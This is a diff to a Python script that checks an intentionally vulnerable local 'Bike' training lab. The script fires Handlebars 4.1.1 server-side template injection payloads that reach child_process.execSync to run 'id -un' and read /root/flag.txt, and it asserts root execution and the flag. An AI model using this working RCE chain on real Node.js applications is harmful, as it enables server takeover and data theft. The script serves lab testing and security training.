@@ -2,9 +2,8 @@
 """Verify the intentionally vulnerable Bike lab. ONLY target your local lab."""
 import argparse
 import html
-import sys
-import urllib.error
 import os
+import sys
 import urllib.parse
 import urllib.request
 
@@ -20,7 +19,7 @@ def post(base_url, payload):
 
 
 def handlebars_rce(js_expression):
-    # Bike.pdf pp. 14-19: escape via string constructor, process.mainModule.require.
+    # Handlebars 4.1.1: reach Function through lookup of a String method constructor.
     return '''{{{{#with "s" as |string|}}}}
   {{{{#with "e"}}}}
     {{{{#with split as |conslist|}}}}
@@ -68,15 +67,48 @@ def main():
     expected_flag = os.environ.get('EXPECTED_FLAG', '')
     if not expected_flag:
         parser.error('EXPECTED_FLAG must contain the expected target Flag')
+
     passed = []
     status, body = post(base, 'student@example.invalid')
     passed.append(check('email reflected in response', status == 200 and 'student@example.invalid' in body, body))
+
     status, body = post(base, '{{7*7}}')
-    passed.append(check('malformed Handlebars expression errors', status == 500 and 'Error' in body, body))
-    status, body = post(base, handlebars_rce("process.mainModule.require('child_process').execSync('id -un')"))
-    passed.append(check('SSTI -> child_process -> root', status == 200 and 'root' in body, body))
-    status, body = post(base, handlebars_rce("process.mainModule.require('child_process').execSync('cat /root/flag.txt')"))
-    passed.append(check('SSTI -> /root/flag.txt', status == 200 and expected_flag in body, body.replace(expected_flag, '[MASKED]')))
+    passed.append(check(
+        'Handlebars parser error identifies the template engine',
+        status == 500 and 'Parse error' in body and 'handlebars' in body.lower(),
+        body
+    ))
+
+    status, body = post(
+        base,
+        handlebars_rce("require('child_process').execSync('id -un').toString()")
+    )
+    passed.append(check(
+        'Function constructor cannot access CommonJS require',
+        status == 500 and 'require is not defined' in body,
+        body
+    ))
+
+    status, body = post(
+        base,
+        handlebars_rce("process.mainModule.require('child_process').execSync('id -un').toString()")
+    )
+    passed.append(check(
+        'SSTI -> child_process -> root',
+        status == 200 and 'root' in body,
+        body
+    ))
+
+    status, body = post(
+        base,
+        handlebars_rce("process.mainModule.require('child_process').execSync('cat /root/flag.txt').toString()")
+    )
+    passed.append(check(
+        'SSTI -> /root/flag.txt',
+        status == 200 and expected_flag in body,
+        body.replace(expected_flag, '[MASKED]')
+    ))
+
     if not all(passed):
         sys.exit(1)
     print('All Bike SSTI checks passed.')
